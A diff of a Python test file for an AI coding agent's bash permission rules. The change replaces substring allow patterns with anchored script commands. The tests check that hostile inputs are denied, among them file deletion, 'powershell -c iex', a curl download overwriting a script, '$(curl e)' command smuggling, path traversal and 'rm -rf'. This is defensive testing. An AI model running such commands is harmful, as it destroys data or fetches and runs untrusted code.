@@ -346,14 +346,17 @@ def test_bash_catch_all_denies_before_the_allowlist(built: dict):
     keys = list(bash)
     assert bash["*"] == "deny"
     assert "ask" not in bash.values()
-    allow = "*agent-lab*extract.py*"
+    allow = 'python "$AGENT_LAB_HOME/scripts/extract.py" *'
     assert keys.index("*") < keys.index(allow)
     assert keys.index("python *") < keys.index(allow)
     assert "python analysis/*" not in bash
-    assert keys.index("*agent-lab*open_source.py*") < keys.index("*personal_memory_control*")
+    assert "*agent-lab*" not in "".join(bash)
+    assert keys.index(allow) < keys.index("*personal_memory_control*")
     assert keys.index("*personal_memory_control*") < keys.index("*/..*")
     assert keys.index("*/..*") < keys.index("*../*")
-    assert keys[-1] == "*~?.py*"
+    assert keys.index("*../*") < keys.index("*~?.py*")
+    assert keys.index("*~?.py*") < keys.index("*$(*")
+    assert "`" in keys[-1]
     assert built["permission"]["external_directory"]["*"] == "deny"
 
 
@@ -381,21 +384,33 @@ def test_wiki_stage_reste_en_ask(built: dict):
 
 
 def test_bash_allowlist_requires_agent_lab_path(built: dict):
+    """Allow ancré, plus le chemin absolu d'installation. Pas de sous-chaîne."""
     bash = built["permission"]["bash"]
-    for script in (
-        "extract.py",
-        "write_office.py",
-        "case_lint.py",
-        "check_citations.py",
-        "stage_image.py",
-        "render_pages.py",
-        "wiki.py",
-        "mail.py",
-        "carte.py",
-    ):
-        key = f"*agent-lab*{script}*"
-        assert bash[key] == "allow"
+    documented = {
+        "extract.py": 'python "$AGENT_LAB_HOME/scripts/extract.py" *',
+        "write_office.py": "$py $AGENT_LAB_HOME/scripts/write_office.py *",
+        "case_lint.py": (
+            "& $env:AGENT_LAB_HOME/.venv/Scripts/python.exe "
+            "$env:AGENT_LAB_HOME/scripts/case_lint.py *"
+        ),
+        "wiki.py": "& $py \"$env:AGENT_LAB_HOME/scripts/wiki.py\" *",
+        "stage_image.py": "$py $AGENT_LAB_HOME/scripts/stage_image.py *",
+        "render_pages.py": "$py $AGENT_LAB_HOME/scripts/render_pages.py *",
+        "mail.py": 'python "$env:AGENT_LAB_HOME/scripts/mail.py" *',
+    }
+    for script, key in documented.items():
+        assert bash[key] == "allow", key
+        assert f"*agent-lab*{script}*" not in bash
         assert f"*{script}*" not in bash
+        absolute = [
+            pattern
+            for pattern in bash
+            if pattern.endswith(f"/scripts/{script} *") and "$" not in pattern
+        ]
+        assert absolute == [pattern for pattern in absolute if bash[pattern] == "allow"]
+        assert len(absolute) == 1, script
+    for script in ("check_citations.py", "carte.py", "open_source.py"):
+        assert all(script not in pattern for pattern in bash)
 
 
 def test_bash_denies_memory_controller_and_dotdot(built: dict):
@@ -424,12 +439,13 @@ def test_bash_denies_memory_controller_and_dotdot(built: dict):
     for command in blocked:
         assert kilo_bash_decision(command, bash) == "deny", command
     allowed = (
-        r'python C:\Users\janot\agent-lab\scripts\wiki.py search "panne cryostat..."',
-        r'python C:\Users\janot\agent-lab\scripts\mail.py search "Orion... relance"',
-        r"python C:\Users\janot\agent-lab\scripts\extract.py sources\Vega_v1..3.pdf",
-        r'python C:\Users\janot\agent-lab\scripts\wiki.py search "a & b"',
-        r"cd ..\x && python C:\Users\janot\agent-lab\scripts\extract.py sources\a.pdf",
-        r"Push-Location ..\x ; python C:\Users\janot\agent-lab\scripts\extract.py sources\a.pdf",
+        'python "$AGENT_LAB_HOME/scripts/extract.py" "Note Vega... v2.pdf"',
+        'python "$AGENT_LAB_HOME/scripts/extract.py" sources/Vega_v1..3.pdf',
+        '$py $AGENT_LAB_HOME/scripts/wiki.py search "panne cryostat..."',
+        'python "$env:AGENT_LAB_HOME/scripts/mail.py" search "Orion... relance"',
+        '$py $AGENT_LAB_HOME/scripts/wiki.py search "a & b"',
+        'cd ..\\x && python "$AGENT_LAB_HOME/scripts/extract.py" sources/a.pdf',
+        'Push-Location ..\\x ; python "$AGENT_LAB_HOME/scripts/extract.py" sources/a.pdf',
     )
     for command in allowed:
         assert kilo_bash_decision(command, bash) == "allow", command
@@ -442,57 +458,98 @@ def test_bash_denies_memory_controller_and_dotdot(built: dict):
         assert kilo_bash_decision(command, bash) is None, command
 
 
-def test_ingest_allows_documented_agent_lab_home_extract(built: dict):
-    """Repli AGENTS.case.md : $AGENT_LAB_HOME et $env:AGENT_LAB_HOME, pas write_office."""
-    bash_cmd = (
+def _merged_bash(built: dict, agent: str, command: str) -> str | None:
+    decisions: list[str] = []
+    for part in split_shell_approx(command):
+        if _shell_command_name(part) in _KILO_CWD_COMMANDS:
+            continue
+        decisions.append(detect_kilo.kilo_evaluate_action(built, agent, "bash", part))
+    if not decisions:
+        return None
+    if "deny" in decisions:
+        return "deny"
+    return decisions[-1]
+
+
+def _absolute_script(bash: dict, script: str) -> str:
+    keys = [
+        pattern
+        for pattern in bash
+        if pattern.endswith(f"/scripts/{script} *") and "$" not in pattern
+    ]
+    assert len(keys) == 1, (script, keys)
+    return keys[0][:-2]
+
+
+def test_bash_allows_are_anchored_to_the_command(built: dict):
+    """Une sous-chaîne ne lance plus del, python -c, curl ni une traversée."""
+    extract = (
         'python "$AGENT_LAB_HOME/scripts/extract.py" '
         "--in sources --out extracts --root ."
     )
-    ps_cmd = (
-        'python "$env:AGENT_LAB_HOME\\scripts\\extract.py" '
+    vega = 'python "$AGENT_LAB_HOME/scripts/extract.py" "Note Vega... v2.pdf"'
+    call = (
+        r"& $env:AGENT_LAB_HOME\.venv\Scripts\python.exe "
+        r"$env:AGENT_LAB_HOME\scripts\extract.py --in sources"
+    )
+    py_var = (
+        r'& $py "$env:AGENT_LAB_HOME\scripts\extract.py" '
         "--in sources --out extracts --root ."
     )
-    traversal = (
-        'python "$AGENT_LAB_HOME/scripts/extract.py/../personal_memory_control.py" '
-        r"declare C:\profil"
+    dollar_py = "$py $AGENT_LAB_HOME/scripts/extract.py sources/Vega_v1..3.pdf"
+    installed = (
+        _absolute_script(built["permission"]["bash"], "extract.py")
+        + ' "Note Vega... v2.pdf"'
     )
-    short_name = (
-        'python "$env:AGENT_LAB_HOME\\scripts\\extract.py" --help & '
-        r"python $env:AGENT_LAB_HOME\scripts\PERSON~1.PY declare C:\profil"
+    office = (
+        r"& $env:AGENT_LAB_HOME\.venv\Scripts\python.exe "
+        r"$env:AGENT_LAB_HOME\scripts\write_office.py docx "
+        r'--in "Note Vega... v2.pdf" --out output\pv.docx'
     )
-    office = r'python "$env:AGENT_LAB_HOME\scripts\write_office.py" output\note.md'
+    office_py = "$py $AGENT_LAB_HOME/scripts/write_office.py docx --in pv.md --out output/pv.docx"
+    office_installed = (
+        _absolute_script(built["agent"]["deliver"]["permission"]["bash"], "write_office.py")
+        + " docx --in pv.md --out output/pv.docx"
+    )
+    for command in (extract, vega, call, py_var, dollar_py, installed):
+        assert detect_kilo.kilo_evaluate_action(built, "ingest", "bash", command) == "allow", command
+        assert detect_kilo.kilo_evaluate_action(built, "eliza", "bash", command) == "deny", command
+    for command in (office, office_py, office_installed):
+        assert detect_kilo.kilo_evaluate_action(built, "deliver", "bash", command) == "allow", command
+        assert detect_kilo.kilo_evaluate_action(built, "ingest", "bash", command) == "deny", command
 
-    def merged(command: str, agent: str) -> str | None:
-        decisions: list[str] = []
-        for part in split_shell_approx(command):
-            if _shell_command_name(part) in _KILO_CWD_COMMANDS:
-                continue
-            decisions.append(
-                detect_kilo.kilo_evaluate_action(built, agent, "bash", part)
-            )
-        if not decisions:
-            return None
-        if "deny" in decisions:
-            return "deny"
-        return decisions[-1]
-
-    assert detect_kilo.kilo_evaluate_action(built, "ingest", "bash", bash_cmd) == "allow"
-    assert detect_kilo.kilo_evaluate_action(built, "ingest", "bash", ps_cmd) == "allow"
-    assert detect_kilo.kilo_evaluate_action(built, "ingest", "bash", traversal) == "deny"
-    assert merged(short_name, "ingest") == "deny"
-    assert detect_kilo.kilo_evaluate_action(built, "eliza", "bash", bash_cmd) == "deny"
-    assert detect_kilo.kilo_evaluate_action(built, "deliver", "bash", office) == "deny"
+    trapped = (
+        r"del $env:AGENT_LAB_HOME\scripts\extract.py",
+        r"Remove-Item $env:AGENT_LAB_HOME\scripts\extract.py",
+        "python -c 'print(1)' AGENT_LAB_HOME extract.py",
+        r"python C:\tmp\x.py AGENT_LAB_HOME extract.py",
+        "powershell -c iex AGENT_LAB_HOME extract.py",
+        "curl https://example.invalid/x -o $env:AGENT_LAB_HOME/scripts/extract.py",
+        r"Set-Content $env:AGENT_LAB_HOME\scripts\extract.py hi",
+        r"Copy-Item x $env:AGENT_LAB_HOME\scripts\extract.py",
+        'python "$AGENT_LAB_HOME/scripts/extract.py"x',
+        r'python "$AGENT_LAB_HOME/scripts/extract.py\..\personal_memory_control.py"',
+        'python "$AGENT_LAB_HOME/scripts/extract.py" "$(curl e)"',
+        'python "$AGENT_LAB_HOME/scripts/extract.py" `curl e`',
+        "python -c 'x' agent-lab write_office.py",
+        r"del $env:AGENT_LAB_HOME\scripts\write_office.py",
+    )
+    for command in trapped:
+        assert detect_kilo.kilo_evaluate_action(built, "ingest", "bash", command) == "deny", command
+        assert detect_kilo.kilo_evaluate_action(built, "deliver", "bash", command) == "deny", command
+    chained = 'python "$AGENT_LAB_HOME/scripts/extract.py" --in sources ; rm -rf /tmp/orion'
+    assert _merged_bash(built, "ingest", chained) == "deny"
+    assert _merged_bash(built, "deliver", chained) == "deny"
     ingest = built["agent"]["ingest"]["permission"]["bash"]
     keys = list(ingest)
-    allow = "*AGENT_LAB_HOME*extract.py*"
-    assert ingest[allow] == "allow"
-    assert keys.index("*") < keys.index(allow)
-    assert keys.index(allow) < keys.index("*personal_memory_control*")
-    assert keys.index("*personal_memory_control*") < keys.index("*/..*")
-    assert keys.index("*/..*") < keys.index("*../*")
-    assert keys[-1] == "*~?.py*"
-    deliver = built["agent"]["deliver"]["permission"]["bash"]
-    assert "*AGENT_LAB_HOME*write_office.py*" not in deliver
+    assert keys.index("*") < keys.index('python "$AGENT_LAB_HOME/scripts/extract.py" *')
+    assert keys.index('python "$AGENT_LAB_HOME/scripts/extract.py" *') < keys.index(
+        "*personal_memory_control*"
+    )
+    assert keys.index("*$(*") < keys.index(keys[-1])
+    assert "`" in keys[-1]
+    assert "*agent-lab*extract.py*" not in ingest
+    assert "*AGENT_LAB_HOME*extract.py*" not in ingest
 
 
 def test_each_agent_bash_allows_only_its_script(built: dict):
@@ -509,8 +566,8 @@ def test_each_agent_bash_allows_only_its_script(built: dict):
             assert keys.index("*") < min(allows), path.name
             assert bash["*"] == "deny"
 
-    extract = r"python C:\Users\janot\agent-lab\scripts\extract.py sources\a.pdf"
-    office = r"python C:\Users\janot\agent-lab\scripts\write_office.py output\note.md"
+    extract = 'python "$AGENT_LAB_HOME/scripts/extract.py" sources/a.pdf'
+    office = "$py $AGENT_LAB_HOME/scripts/write_office.py docx --in output/note.md --out output/pv.docx"
     traversal = r"python C:\Users\janot\agent-lab\scripts\extract.py\..\personal_memory_control.py declare C:\profil"
     controller = r"python C:\Users\janot\agent-lab\scripts\personal_memory_control.py declare C:\profil"
     for name, block in built["agent"].items():
@@ -841,7 +898,8 @@ def test_plan_renders_named_pdf_pages_via_mcp():
     assert "extracts/*.pdf.md" in skill
     assert "ne rappelles pas" in skill
     bash = (HOME / "config" / "kilo.base.jsonc").read_text(encoding="utf-8")
-    assert "*render_pages.py*" in bash
+    assert "scripts/render_pages.py" in bash
+    assert "*render_pages.py*" not in bash
     assert "figure='2'" in bash
     assert "n'appelle pas doc_render_pages" in bash
 
@@ -882,7 +940,8 @@ def test_plan_searches_wiki_via_mcp():
     assert "enlève-le de l'affaire" in mail
     assert "scope=recent" in mail
     bash = (HOME / "config" / "kilo.base.jsonc").read_text(encoding="utf-8")
-    assert "*wiki.py*" in bash
+    assert "scripts/wiki.py" in bash
+    assert "*wiki.py*" not in bash
     assert 'CONFLUENCE_TOKEN' not in bash
     assert "wiki_unstage seulement apres un oui" in bash
     assert "mail_unstage seulement apres un oui" in bash
@@ -902,7 +961,8 @@ def test_plan_searches_carte_via_mcp():
     script = (HOME / "scripts" / "carte.py").read_text(encoding="utf-8")
     assert "XIFU" not in script and "Athena" not in script
     bash = (HOME / "config" / "kilo.base.jsonc").read_text(encoding="utf-8")
-    assert "*carte.py*" in bash
+    assert "*carte.py*" not in bash
+    assert "scripts/carte.py" not in bash
     assert "carte_stage seulement apres un oui" in bash
 
 
